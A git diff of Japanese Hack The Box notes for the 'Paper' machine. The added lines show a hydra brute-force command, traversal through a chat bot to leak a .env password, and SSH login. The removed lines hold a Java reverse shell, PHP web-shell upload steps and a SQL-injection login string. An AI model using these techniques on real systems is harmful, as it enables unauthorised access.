@@ -149,6 +149,9 @@ http://office.paper/wp-login.php
 hydra -l prisonmike -L ~/SecLists/Passwords/Common-Credentials/10-million-password-list-top-1000000.txt  office.paper  http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In&redirect_to=http%3A%2F%2Foffice.paper%2Fwp-admin%2F&testcookie=1:F=The password you entered for the username" -V
 ```
 
+
+## Foothold
+
 wordpressの脆弱性を突いてみる。
 ```
 ┌──(kali㉿kali)-[~/share/ctf/htb/paper]
@@ -193,147 +196,76 @@ http://chat.office.paper/register/8qozr226AhkCHZdyY
 rocket chatにつながる
 http://chat.office.paper/home
 
-### FTPに繋いでみる。
+botに話しかけて、SSHログインするための情報を収集していくはず・・・。
 
-```text
-┌──(kali㉿kali)-[~/htb/Crocodile]
-└─$ ftp crocodile.htb                                                         
+ID：dwight
+
+recyclops list ../
+recyclops list ../.ssh
+recyclops list ../hubot
+recyclops file ../hubot/.env
+ <!=====Contents of file ../hubot/.env=====>
+export ROCKETCHAT_URL='http://127.0.0.1:48320'
+export ROCKETCHAT_USER=recyclops
+export ROCKETCHAT_PASSWORD=Queenofblad3s!23
+export ROCKETCHAT_USESSL=false
+export RESPOND_TO_DM=true
+export RESPOND_TO_EDITED=true
+export PORT=8000
+export BIND_ADDRESS=127.0.0.1
+<!=====End of file ../hubot/.env=====>
+
+rocket chatにrecyclops/Queenofblad3s!23でログインするも拒絶される。
+
+![[Pasted image 20220521171719.png]]
+
+### sshでアクセス
+```
+$ ssh dwight@paper.htb 
+PW: Queenofblad3s!23
+[dwight@paper ~]$ id
+uid=1004(dwight) gid=1004(dwight) groups=1004(dwight)
 ```
 
-### MySQLに繋いでみる。
-```text
-$mysql -u root -h 10.129.182.210
 ```
+┌──(kali㉿kali)-[~/share/ctf/htb/paper]
+└─$ cat /etc/passwd
 
-### RemoteDesctopに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $xfreerdp /v:10.129.185.113 /cert:ignore /u:Administrator
-```
-
-### SMBに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient -L 10.129.185.108 
-Enter WORKGROUP\htb-meruneru's password: 
-
-	Sharename       Type      Comment
-	---------       ----      -------
-	ADMIN$          Disk      Remote Admin
-	C$              Disk      Default share
-	IPC$            IPC       Remote IPC
-	WorkShares      Disk     
-
-┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient  //10.129.185.108/WorkShares
-Enter WORKGROUP\htb-meruneru's password: 
-Try "help" to get a list of possible commands.
-smb: \> 
-smb: \> ls
-  .                                   D        0  Mon Mar 29 08:22:01 2021
-  ..                                  D        0  Mon Mar 29 08:22:01 2021
-  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
-  James.P                             D        0  Thu Jun  3 08:38:03 2021
-
-smb: \> get Amy.J\worknotes.txt 
-getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
-smb: \> get James.P\flag.txt 
-getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
-smb: \> 
-
-```
-
-### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
-
-```text
-┌──(kali㉿kali)-[~/tool/impacket]
-└─$ psexec.py administrator:@10.129.59.146
-                                                       
-```
-
-### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
-
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
-
-```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
+rtkit:x:172:172:RealtimeKit:/proc:/sbin/nologin
+qemu:x:107:107:qemu user:/:/sbin/nologin
+apache:x:48:48:Apache:/usr/share/httpd:/sbin/nologin
+cockpit-ws:x:996:993:User for cockpit-ws:/:/sbin/nologin
+pulse:x:171:171:PulseAudio System Daemon:/var/run/pulse:/sbin/nologin
+usbmuxd:x:113:113:usbmuxd user:/:/sbin/nologin
+unbound:x:995:990:Unbound DNS resolver:/etc/unbound:/sbin/nologin
+rpc:x:32:32:Rpcbind Daemon:/var/lib/rpcbind:/sbin/nologin
+gluster:x:994:989:GlusterFS daemons:/run/gluster:/sbin/nologin
+chrony:x:993:987::/var/lib/chrony:/sbin/nologin
+libstoragemgmt:x:992:986:daemon account for libstoragemgmt:/var/run/lsm:/sbin/nologin
+saslauth:x:991:76:Saslauthd user:/run/saslauthd:/sbin/nologin
+dnsmasq:x:985:985:Dnsmasq DHCP and DNS server:/var/lib/dnsmasq:/sbin/nologin
+radvd:x:75:75:radvd user:/:/sbin/nologin
+clevis:x:984:983:Clevis Decryption Framework unprivileged user:/var/cache/clevis:/sbin/nologin
+pegasus:x:66:65:tog-pegasus OpenPegasus WBEM/CIM services:/var/lib/Pegasus:/sbin/nologin
+sssd:x:983:981:User for sssd:/:/sbin/nologin
+colord:x:982:980:User for colord:/var/lib/colord:/sbin/nologin
+rpcuser:x:29:29:RPC Service User:/var/lib/nfs:/sbin/nologin
+setroubleshoot:x:981:979::/var/lib/setroubleshoot:/sbin/nologin
+pipewire:x:980:978:PipeWire System Daemon:/var/run/pipewire:/sbin/nologin
+gdm:x:42:42::/var/lib/gdm:/sbin/nologin
+gnome-initial-setup:x:979:977::/run/gnome-initial-setup/:/sbin/nologin
+insights:x:978:976:Red Hat Insights:/var/lib/insights:/sbin/nologin
+sshd:x:74:74:Privilege-separated SSH:/var/empty/sshd:/sbin/nologin
+avahi:x:70:70:Avahi mDNS/DNS-SD Stack:/var/run/avahi-daemon:/sbin/nologin
+tcpdump:x:72:72::/:/sbin/nologin
+mysql:x:27:27:MySQL Server:/var/lib/mysql:/sbin/nologin
+nginx:x:977:975:Nginx web server:/var/lib/nginx:/sbin/nologin
+mongod:x:976:974:mongod:/var/lib/mongo:/bin/false
+rocketchat:x:1001:1001::/home/rocketchat:/bin/bash
+dwight:x:1004:1004::/home/dwight:/bin/bash
 
 ```
 
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-### ソフトバージョンをもとに、github等で脆弱性まとめがないか
-
-### mfsconsole関連で攻撃方法がないか調べてみる。
-
-## Foothold
-### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
-
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
-
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
-
-### 使いやすいシェル
-
-```
-python3 -c'import pty;pty.spawn("/bin/bash")'
-```
 
 ## 管理者権限を取得
 
@@ -354,15 +286,25 @@ strapi@horizontall:/tmp$ ./linpeas.sh
 
 ```
 
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
+```
+╔══════════╣ Sudo version                                                                                     
+╚ https://book.hacktricks.xyz/linux-unix/privilege-escalation#sudo-version                                    
+Sudo version 1.8.29                                                                                           
+                                       
+╔══════════╣ PATH                                                                                             
+╚ https://book.hacktricks.xyz/linux-unix/privilege-escalation#writable-path-abuses                            
+/home/dwight/.local/bin:/home/dwight/bin:/usr/local/bin:/usr/bin:/usr/local/sbin:/usr/sbin                    
+New path exported: /home/dwight/.local/bin:/home/dwight/bin:/usr/local/bin:/usr/bin:/usr/local/sbin:/usr/sbin:
+/sbin:/bin       
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
+╔══════════╣ Cron jobs                                                                                        
+╚ https://book.hacktricks.xyz/linux-unix/privilege-escalation#scheduled-cron-jobs
+/usr/bin/crontab
+@reboot /home/dwight/bot_restart.sh >> /home/dwight/hubot/.hubot.log 2>&1
+incrontab Not Found                                    
+-rw-r--r--. 1 root root   0 Nov  8  2019 /etc/cron.deny
+-rw-r--r--. 1 root root 451 Jan 12  2021 /etc/crontab
 
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
+```
 
-
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+https://github.com/secnigma/CVE-2021-3560-Polkit-Privilege-Esclation
